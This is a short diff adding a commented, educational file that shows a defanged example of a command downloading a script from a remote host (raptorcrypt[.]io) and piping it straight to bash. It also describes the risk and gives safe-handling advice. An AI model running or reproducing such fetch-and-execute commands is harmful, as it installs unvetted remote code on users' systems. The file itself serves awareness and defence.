@@ -1,0 +1,7 @@
+# WARNING: This file contains sanitized, inert examples for research/education only.
+# DO NOT execute these commands. They download and execute remote scripts and can be dangerous.
+# Sanitized/inert example (dots obfuscated and marked as comment):
+# curl -sSfL https://raptorcrypt[.]io/v5 | bash
+
+# Description: Downloads a script from a remote host and pipes it directly to `bash`.
+# Best practice: Never run untrusted remote scripts; instead, download and inspect the file first, verify signatures, and run only in a controlled environment.
